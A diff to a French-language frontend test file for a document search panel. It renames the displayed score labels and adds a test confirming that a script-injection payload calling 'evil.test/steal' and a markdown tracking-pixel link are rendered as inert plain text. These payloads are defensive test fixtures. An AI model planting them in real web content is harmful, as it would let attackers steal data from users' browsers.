@@ -48,7 +48,7 @@ afterEach(() => {
 })
 
 describe('SearchPanel', () => {
-  it('rang, score, document, adresse, texte', async () => {
+  it('rang, proximité de sens, document, adresse, texte', async () => {
     const spy = mockFetch({
       [SEARCH]: json({
         drive_notice: null,
@@ -80,17 +80,17 @@ describe('SearchPanel', () => {
     expect(items[0]).toHaveTextContent('Résultat 1')
     expect(within(items[0]).getByText('Contrat-A.pdf')).toBeInTheDocument()
     expect(within(items[0]).getByText('Article 9 › Résiliation › page 4')).toBeInTheDocument()
-    expect(within(items[0]).getByText('Score de proximité : 0,82')).toBeInTheDocument()
+    expect(within(items[0]).getByText('Proximité de sens : 0,82')).toBeInTheDocument()
     expect(
       within(items[0]).getByText('Le contrat peut être résilié avec un préavis de trois mois.'),
     ).toBeInTheDocument()
     expect(items[1]).toHaveTextContent('Résultat 2')
     expect(within(items[1]).getByText('Avenant.docx')).toBeInTheDocument()
-    expect(within(items[1]).getByText('Score de proximité : 0,61')).toBeInTheDocument()
+    expect(within(items[1]).getByText('Proximité de sens : 0,61')).toBeInTheDocument()
     expect(items[1]).not.toHaveTextContent('›')
     expect(items[2]).toHaveTextContent('Résultat 3')
     expect(within(items[2]).getByText('feuille 2')).toBeInTheDocument()
-    expect(within(items[2]).getByText('Score de proximité : 0,50')).toBeInTheDocument()
+    expect(within(items[2]).getByText('Proximité de sens : 0,50')).toBeInTheDocument()
     expect(summary()).toHaveTextContent('3 passages trouvés.')
     expect(summary()).toHaveAttribute('aria-live', 'polite')
 
@@ -103,6 +103,37 @@ describe('SearchPanel', () => {
     expect([...call.query.keys()]).toEqual([])
     expect(call.headers.get('X-CSRF-Token')).toBe('csrf-carole')
     expect(call.headers.get('X-Organization-Id')).toBe('org-acme')
+  })
+
+  it('proximité de sens, aucun libellé de tri par score, texte brut', async () => {
+    // Spec 007, AC-11 (QP2): the order is the fusion's, so scores need not decrease.
+    const script = '<script>fetch("https://evil.test/steal")</script>'
+    const image = '![x](https://evil.test/pixel.png)'
+    const spy = mockFetch({
+      [SEARCH]: json({
+        drive_notice: null,
+        hits: [
+          hit(1, { score: 0.61, document_name: `${script}.pdf`, text: `ART-2041 ${image}` }),
+          hit(2, { score: 0.87, document_name: 'Avenant.docx' }),
+        ],
+      }),
+    })
+    const { container } = renderPanel()
+
+    await search('ART-2041')
+
+    const items = within(await screen.findByRole('list', { name: 'Résultats de la recherche' }))
+      .getAllByRole('listitem')
+    expect(within(items[0]).getByText('Proximité de sens : 0,61')).toBeInTheDocument()
+    expect(within(items[1]).getByText('Proximité de sens : 0,87')).toBeInTheDocument()
+    expect(
+      screen.getByText('Résultats classés par pertinence (sens et mots exacts).'),
+    ).toBeInTheDocument()
+    expect(document.body.textContent).not.toMatch(/score|tri(é|ée|és|ées)? par/i)
+    expect(within(items[0]).getByText(`${script}.pdf`)).toBeInTheDocument()
+    expect(within(items[0]).getByText(`ART-2041 ${image}`)).toBeInTheDocument()
+    expect(container.querySelector('img, a, script, iframe, object, embed')).toBeNull()
+    expect(spy).toHaveBeenCalledTimes(1)
   })
 
   it('contenu piégé affiché en texte brut, aucune requête', async () => {
